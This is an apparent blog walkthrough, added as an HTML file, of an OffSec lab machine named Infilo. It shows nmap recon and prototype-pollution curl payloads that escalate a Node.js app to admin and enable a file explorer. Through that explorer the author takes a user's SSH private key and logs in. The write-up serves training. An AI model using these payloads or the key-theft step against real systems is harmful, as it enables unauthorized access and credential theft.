@@ -1,0 +1,138 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Offensive security writeup — penetration testing lab walkthrough.">
+    <meta name="keywords" content="penetration testing, pentesting, OSCP, TryHackMe, cybersecurity, ethical hacking">
+    <meta name="author" content="Darkstar">
+    <meta name="robots" content="index, follow">
+    <title>Offsec - Infilo - Walktrough — Darkstar</title>
+    <link rel="icon" href="/favicon.svg" type="image/svg+xml">
+
+    <script src="../../../assets/js/theme.js"></script>
+    <link rel="stylesheet" href="../../../assets/css/writeup.css">
+    <link rel="stylesheet" href="../../../assets/css/global.css">
+    <link rel="stylesheet" href="../../../assets/css/index.css">
+    <link rel="stylesheet" href="../../../assets/css/code.css">
+    <link rel="stylesheet" href="../../../assets/css/explain.css">
+
+    <script src="../../../assets/js/nav.js" defer></script>
+    <script src="../../../assets/js/footer.js" defer></script>
+    <script src="../../../assets/js/zoomer.js" defer></script>
+    <script src="../../../assets/js/writeup.js" defer></script>
+</head>
+<body>
+    <!-- Site header is injected by assets/js/nav.js -->
+    <main>
+        <article class="writeup">
+            <div class="lab-header">
+                <h1 class="lab-title">Offsec - Infilo - Walktrough</h1>
+
+                <ul class="lab-meta">
+                    <li><strong>Date</strong> 2026-05-24</li>
+                    <li><strong>Platform</strong> Offsec</li>
+                    <li><strong>Difficulty</strong> Medium</li>
+                    <li><strong>Team</strong> <span class="team-badge red">Red Team</span></li>
+                    <li><strong>Link</strong> <a href="https://portal.offsec.com/machine/infilo-212274" target="_blank" rel="noopener noreferrer">Open Lab ↗</a></li>
+                    <li><strong>Tags</strong> <span class="tag">prototype pollution</span> <span class="tag">SSH</span> <span class="tag">Node.js</span></li>
+                </ul>
+            </div>
+
+            <section class="writeup-section">
+                <h2 class="section-title">Reconnaissance</h2>
+
+                <p>Let's start with a port scan:</p>
+                <div class="command-wrapper output-block">
+    <div class="output-label">sudo nmap -p- 192.168.216.152</div>
+    <pre><code data-copy-content="└─$ sudo nmap -p- $IP&#10;[sudo] password for londra:&#10;Starting Nmap 7.99 ( https://nmap.org ) at 2026-05-19 19:53 +0200&#10;Nmap scan report for 192.168.216.152&#10;Host is up (0.022s latency).&#10;Not shown: 65532 closed tcp ports (reset)&#10;PORT     STATE SERVICE&#10;22/tcp   open  ssh&#10;80/tcp   open  http&#10;3000/tcp open  ppp&#10;&#10;Nmap done: 1 IP address (1 host up) scanned in 10.02 seconds">└─$ sudo nmap -p- $IP
+[sudo] password for londra:
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-05-19 19:53 +0200
+Nmap scan report for 192.168.216.152
+Host is up (0.022s latency).
+Not shown: 65532 closed tcp ports (reset)
+PORT     STATE SERVICE
+22/tcp   open  ssh
+80/tcp   open  http
+3000/tcp open  ppp
+
+Nmap done: 1 IP address (1 host up) scanned in 10.02 seconds</code></pre>
+</div>
+                <p>The scan reveals three open ports: <b>22</b> (SSH), <b>80</b> (HTTP), and <b>3000</b>. Follow up with a version and script scan to confirm what is running on each:</p>
+                <div class="command-wrapper output-block">
+    <div class="output-label">sudo nmap -p22,80,3000 -A 192.168.216.152</div>
+    <pre><code data-copy-content="└─$ sudo nmap -p22,80,3000 -A $IP&#10;Starting Nmap 7.99 ( https://nmap.org )&#10;Nmap scan report for 192.168.216.152&#10;Host is up (0.023s latency).&#10;&#10;PORT     STATE SERVICE VERSION&#10;22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.11 (Ubuntu Linux; protocol 2.0)&#10;| ssh-hostkey:&#10;|   256 f2:5a:a9:66:65:3e:d0:b8:9d:a5:16:8c:e8:16:37:e2 (ECDSA)&#10;|_  256 9b:2d:1d:f8:13:74:ce:96:82:4e:19:35:f9:7e:1b:68 (ED25519)&#10;80/tcp   open  http    Apache httpd 2.4.58 ((Ubuntu))&#10;|_http-title: Site doesn't have a title (text/html).&#10;|_http-server-header: Apache/2.4.58 (Ubuntu)&#10;3000/tcp open  http    Node.js Express framework&#10;|_http-title: Infilo - Advanced Web File Explorer&#10;Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port&#10;Device type: general purpose|router&#10;Running: Linux 4.X|5.X, MikroTik RouterOS 7.X&#10;OS CPE: cpe:/o:linux:linux_kernel:4 cpe:/o:linux:linux_kernel:5 cpe:/o:mikrotik:routeros:7 cpe:/o:linux:linux_kernel:5.6.3&#10;OS details: Linux 4.15 - 5.19, Linux 5.0 - 5.14, MikroTik RouterOS 7.2 - 7.5 (Linux 5.6.3)&#10;Network Distance: 4 hops&#10;Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel">└─$ sudo nmap -p22,80,3000 -A $IP
+Starting Nmap 7.99 ( https://nmap.org )
+Nmap scan report for 192.168.216.152
+Host is up (0.023s latency).
+
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.11 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 f2:5a:a9:66:65:3e:d0:b8:9d:a5:16:8c:e8:16:37:e2 (ECDSA)
+|_  256 9b:2d:1d:f8:13:74:ce:96:82:4e:19:35:f9:7e:1b:68 (ED25519)
+80/tcp   open  http    Apache httpd 2.4.58 ((Ubuntu))
+|_http-title: Site doesn't have a title (text/html).
+|_http-server-header: Apache/2.4.58 (Ubuntu)
+3000/tcp open  http    Node.js Express framework
+|_http-title: Infilo - Advanced Web File Explorer
+Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port
+Device type: general purpose|router
+Running: Linux 4.X|5.X, MikroTik RouterOS 7.X
+OS CPE: cpe:/o:linux:linux_kernel:4 cpe:/o:linux:linux_kernel:5 cpe:/o:mikrotik:routeros:7 cpe:/o:linux:linux_kernel:5.6.3
+OS details: Linux 4.15 - 5.19, Linux 5.0 - 5.14, MikroTik RouterOS 7.2 - 7.5 (Linux 5.6.3)
+Network Distance: 4 hops
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</code></pre>
+</div>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Enumeration</h2>
+
+                <p>Navigating to the target IP in the browser redirects to <b>http://infilo.local:3000/</b>.<br>
+Add <b>infilo.local</b> to <b>/etc/hosts</b> to resolve the hostname, then reload the page:</p>
+                <img src="images/infilioHome.png" class="lab-image zoomable" alt="">
+                <p>Clicking <b>Try The Demo</b> reveals a file explorer feature, currently locked:</p>
+                <img src="images/fileExplorerLocked.png" class="lab-image zoomable" alt="">
+                <p>The home page offers a download of the application's source code:</p>
+                <img src="images/downloadZip.png" class="lab-image zoomable" alt="">
+                <p>The lab description flags this application as vulnerable to <b>prototype pollution</b>.<br>
+Reviewing the source code with that in mind, the following function stands out as the attack vector:</p>
+                <img src="images/vulnCode.png" class="lab-image zoomable" alt="">
+                <p>The <b>deepMerge</b> function iterates over user-supplied keys and, when a value is an object, calls <b>Object.assign</b> on the target, discarding the key entirely and merging the value's contents one level up. There is no filtering of dangerous keys, making it possible to overwrite arbitrary object properties.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Exploitation</h2>
+
+                <p>By sending a carefully nested payload, the broken merge can be used to overwrite the <b>profile.role</b> property and escalate to admin, then enable the file explorer:</p>
+                <div class="command-wrapper">
+                    <pre><code data-copy-content="curl -X POST http://infilo.local:3000/api/profile/update -H &quot;Content-Type: application/json&quot; -d '{&quot;x&quot;: {&quot;profile&quot;: {&quot;role&quot;: &quot;admin&quot;}}}' -c cookies.txt">└─$ curl -X POST http://infilo.local:3000/api/profile/update -H "Content-Type: application/json" -d '{"x": {"profile": {"role": "admin"}}}' -c cookies.txt"</code></pre>
+                </div>
+                <p>The response confirms admin privileges. The session cookie is saved to <b>cookies.txt</b>:</p>
+                <img src="images/cookieValue.png" class="lab-image zoomable" alt="">
+                <p>Copy the cookie value and inject it via the browser's developer tools:</p>
+                <img src="images/devToolReplaceCookie-1.png" class="lab-image zoomable" alt="">
+                <p>After reloading the page, the session is now authenticated as admin:</p>
+                <img src="images/WhoopWhoopIAmAdmin.png" class="lab-image zoomable" alt="">
+                <p>With admin access established, enable the file explorer using the same merge technique against the settings endpoint:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="curl -X POST http://infilo.local:3000/api/settings/update -H &quot;Content-Type: application/json&quot; -b cookies.txt -d '{&quot;x&quot;: {&quot;features&quot;: {&quot;fileExplorer&quot;: true}}}'">└─$ curl -X POST http://infilo.local:3000/api/settings/update -H &quot;Content-Type: application/json&quot; -b cookies.txt -d '{&quot;x&quot;: {&quot;features&quot;: {&quot;fileExplorer&quot;: true}}}'</code></pre>
+</div>
+                <p>The file explorer is now active, exposing the server's filesystem:</p>
+                <img src="images/sshPrivateKey.png" class="lab-image zoomable" alt="">
+                <p>The private SSH key for user <b>tony</b> is accessible at <b>/home/tony/.ssh/id_rsa</b>.<br>
+Download it and use it to authenticate via SSH:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="chmod 600 &amp;&amp; ssh tony@$IP -i id_rsa">└─$ chmod 600 &amp;&amp; ssh tony@$IP -i id_rsa</code></pre>
+</div>
+                <p>Access to tony's account is confirmed and the first and only flag is retrieved:</p>
+                <img src="images/firstFlag.png" class="lab-image zoomable" alt="">
+                <p>That's it. I hope that you, just like me, learned something new today!</p>
+            </section>
+        </article>
+    </main>
+
+    <footer>
+        Copyleft &copy; <span id="year"></span> &nbsp;·&nbsp; Darkstar
+    </footer>
+</body>
+</html>
